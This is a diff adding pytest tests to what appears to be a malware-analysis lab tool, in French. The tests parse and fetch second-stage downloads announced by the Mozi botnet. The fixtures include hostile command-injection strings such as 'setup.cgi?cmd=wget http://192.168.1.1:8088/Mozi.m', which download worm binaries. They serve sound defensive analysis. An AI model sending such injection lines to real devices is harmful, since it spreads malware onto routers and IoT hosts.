@@ -178,3 +178,48 @@ def test_ctl_processus_refuse_un_nom_invalide(tmp_path):
     env = {"SECUBOX_DEVICELAB_ESSAI": str(tmp_path), "PATH": "/usr/bin:/bin"}
     for nom in ("x", "devlab-../1", "devlab-20261210201518-98f4f99"):
         assert subprocess.run([str(CTL), "processus", nom], capture_output=True, env=env).returncode == 2
+
+
+def test_annonces_du_ver(tmp_path):
+    (tmp_path / "c2").mkdir()
+    (tmp_path / "c2" / "001.bin").write_bytes(b"GET /setup.cgi?cmd=wget%20http://192.168.1.1:8088/Mozi.m%20-O ..."
+                                              b" wget http://192.168.1.1:8088/Mozi.m ; http://h:8088/Mozi.a")
+    (tmp_path / "flux.jsonl").write_bytes(b'{"dest":"x/shell?wget+http://192.168.1.1:8088/Mozi.7"}\n'
+                                          b'{"dest":"http://h:99999/z http://h:1/../x"}\n')
+    assert passage._annonces(tmp_path) == [(8088, "Mozi.m"), (8088, "Mozi.a"), (8088, "Mozi.7")]
+
+
+def test_seconde_charge_tiree_du_clone_seulement(tmp_path, monkeypatch):
+    import http.server
+    import threading
+
+    class H(http.server.BaseHTTPRequestHandler):
+        def do_GET(self):
+            self.send_response(200 if self.path == "/Mozi.m" else 404)
+            self.end_headers()
+            if self.path == "/Mozi.m":
+                self.wfile.write(CHARGE)
+
+        def log_message(self, *a):
+            pass
+
+    srv = http.server.HTTPServer(("127.0.0.1", 0), H)
+    threading.Thread(target=srv.serve_forever, daemon=True).start()
+    port = srv.server_address[1]
+    # adresse hors pont : refus avant toute socket
+    assert passage._tirer_seconde("127.0.0.1", port, "Mozi.m", tmp_path)["statut"] == "cible_hors_pont"
+    monkeypatch.setattr(passage.rejeu_reseau, "_cible_ok", lambda a: True)
+    r = passage._tirer_seconde("127.0.0.1", port, "Mozi.m", tmp_path)
+    assert r["statut"] == "tiree" and r["sha256"] == hashlib.sha256(CHARGE).hexdigest()
+    assert (tmp_path / "secondes" / r["sha256"]).read_bytes() == CHARGE
+    assert passage._tirer_seconde("127.0.0.1", port, "Mozi.a", tmp_path)["statut"] == "refus_ou_vide"
+
+    class C:
+        adresse = "127.0.0.1"
+    (tmp_path / "c2").mkdir()
+    (tmp_path / "c2" / "1").write_bytes(f"wget http://192.168.1.1:{port}/Mozi.m".encode())
+    rap = {"catalogue": [{"nom": "i", "sha256": hashlib.sha256(CHARGE).hexdigest()}]}
+    passage._suivre_annonces(rap, C(), tmp_path)
+    passage._suivre_annonces(rap, C(), tmp_path)  # déjà tirée : pas de doublon
+    srv.shutdown()
+    assert [(x["nom"], x["statut"], x["identique_a_la_charge"]) for x in rap["secondes_charges"]] == [("Mozi.m", "tiree", True)]
